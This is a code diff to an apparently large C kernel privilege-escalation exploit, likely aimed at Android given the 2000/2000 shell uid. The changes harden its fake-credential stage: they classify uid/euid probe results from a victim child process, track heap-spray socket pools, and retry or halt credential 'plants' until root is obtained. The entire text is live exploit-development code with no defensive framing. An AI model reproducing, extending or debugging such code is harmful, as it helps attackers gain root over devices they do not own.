@@ -1213,6 +1213,32 @@ static int child_report_read(int fd, struct child_report *rep, int timeout_ms)
     return 0;
 }
 
+enum fake_probe_state
+{
+    FAKE_PROBE_OK = 0,
+    FAKE_PROBE_MISS,
+    FAKE_PROBE_CLOBBER,
+    FAKE_PROBE_INVALID,
+};
+
+/*
+ * A fake-cred probe is only trusted when it matches one of the states the
+ * endgame can explain: uid/euid 0 (success), the original 2000/2000 (the
+ * plant did not stick), or euid 0 with a non-2000 uid (the swap stuck and
+ * the erase clobbered uid).  Mixed or unexpected values park instead of
+ * feeding another repair plant into an unknown cred state.
+ */
+static int fake_probe_state(const struct child_report *r)
+{
+    if (r->uid == 0 && r->euid == 0)
+        return FAKE_PROBE_OK;
+    if (r->uid == 2000 && r->euid == 2000)
+        return FAKE_PROBE_MISS;
+    if (r->euid == 0 && r->uid != 2000)
+        return FAKE_PROBE_CLOBBER;
+    return FAKE_PROBE_INVALID;
+}
+
 static int wr(const char *p, const char *s)
 {
     int fd = open(p, O_WRONLY);
@@ -3517,6 +3543,7 @@ struct spray_arg
 static void pool_fill(void)
 {
     int snd = 16 << 20;
+    int *pn = (g_pool == g_pool_b) ? &g_pool_b_n : &g_pool_a_n;
 
     if (g_pool_n)
         return;
@@ -3527,6 +3554,7 @@ static void pool_fill(void)
         setsockopt(g_pool[i][0], SOL_SOCKET, SO_SNDBUF, &snd, sizeof(snd));
         setsockopt(g_pool[i][1], SOL_SOCKET, SO_RCVBUF, &snd, sizeof(snd));
         g_pool_n++;
+        (*pn)++;
     }
     if (!g_pool_n)
         park_forever("no spray sockets");
@@ -3837,7 +3865,7 @@ static int strict_plant_mode(int mode)
         mode == PLANT_KPTR || mode == PLANT_PERF || mode == PLANT_NOTIFY)
         return 1;
     if (mode == PLANT_ZERO)
-        return vendor_conf_enabled();
+        return VR_TP_FUNCS_STATIC != 0;
     return 0;
 }
 
@@ -7797,6 +7825,12 @@ int main(int argc, char **argv)
         if (send_go_msg(go_fd, 'P') ||
             child_report_read(st_fd, &crep, 10000))
             park_forever("child probe failed");
+        if (fake_probe_state(&crep) == FAKE_PROBE_INVALID)
+        {
+            logf("[!] invalid fake cred probe uid=%d euid=%d\n",
+                 crep.uid, crep.euid);
+            park_forever("invalid fake cred probe");
+        }
         for (int a = 1; a <= 6 && !landed; a++)
         {
             if (crep.uid == 0 && crep.euid == 0)
@@ -7840,23 +7874,34 @@ int main(int argc, char **argv)
             if (send_go_msg(go_fd, 'P') ||
                 child_report_read(st_fd, &crep, 10000))
                 park_forever("child probe failed");
-            if (crep.uid == 0 && crep.euid == 0)
             {
-                landed = 1;
-                break;
-            }
-            if (crep.uid == 2000 && crep.euid == 2000)
-            {
-                /*
-                 * The swap did not stick: the victim reached exec's
-                 * posix_cpu_timers_exit before SIGKILL, so the stale erase
-                 * never ran on the payload.  Nothing references this page,
-                 * so release the pin and retry with a fresh victim.
-                 */
-                logf("[!] fake_cred plant %d left child uid=%d; retrying\n",
-                     a, crep.uid);
-                g_fake_pinned = 0;
-                continue;
+                int ps = fake_probe_state(&crep);
+
+                if (ps == FAKE_PROBE_OK)
+                {
+                    landed = 1;
+                    break;
+                }
+                if (ps == FAKE_PROBE_MISS)
+                {
+                    /*
+                     * The swap did not stick: the victim reached exec's
+                     * posix_cpu_timers_exit before SIGKILL, so the stale
+                     * erase never ran on the payload.  Nothing references
+                     * this page, so release the pin and retry with a fresh
+                     * victim.
+                     */
+                    logf("[!] fake_cred plant %d left child uid=%d; "
+                         "retrying\n", a, crep.uid);
+                    g_fake_pinned = 0;
+                    continue;
+                }
+                if (ps == FAKE_PROBE_INVALID)
+                {
+                    logf("[!] invalid fake cred probe uid=%d euid=%d\n",
+                         crep.uid, crep.euid);
+                    park_forever("invalid fake cred probe");
+                }
             }
             /*
              * The swap did stick (uid/euid are the fake cred's, not 2000)
@@ -7889,6 +7934,18 @@ int main(int argc, char **argv)
             if (send_go_msg(go_fd, 'P') ||
                 child_report_read(st_fd, &crep, 10000))
                 park_forever("child probe failed");
+            {
+                int ps = fake_probe_state(&crep);
+
+                if (ps == FAKE_PROBE_OK)
+                    break;
+                if (ps != FAKE_PROBE_CLOBBER)
+                {
+                    logf("[!] invalid fake cred probe uid=%d euid=%d after "
+                         "repair\n", crep.uid, crep.euid);
+                    park_forever("invalid fake cred probe");
+                }
+            }
             if (crep.uid != 0 || crep.euid != 0)
                 logf("[!] fake_uid/euid repair %d left uid=%d euid=%d; "
                      "retrying\n", a, crep.uid, crep.euid);
